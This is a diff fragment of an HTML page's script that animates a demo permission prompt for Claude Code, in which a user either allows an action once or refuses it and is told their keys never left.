+const allow = document.getElementById("allow"), refuse = document.getElementById("refuse");
+let open = true;
+function answer(no) {
+  if (!open) { open = true; [asks.textContent, why.textContent] = first; stage.className = "commands"; stage.hidden = false; wantHalt = 0; allow.textContent = "Allow Once"; refuse.hidden = false; return; }
+  open = false; refuse.hidden = true; allow.textContent = "Show me again";
+  asks.textContent = no ? "No." : "This once."; why.textContent = no ? "Your keys never left. Claude Code is told no and carries on with its work." : "Next time, he asks again.";
+  if (!no) return void (stage.hidden = true);
+  wantHalt = 1; ring = 0; stage.classList.add("held"); setTimeout(() => { if (!open) { stage.classList.add("dropped"); wantHalt = 0; } }, 1500);
+}
+allow.addEventListener("click", () => answer(false)); refuse.addEventListener("click", () => answer(true));
 </script>
 </body>
 </html>
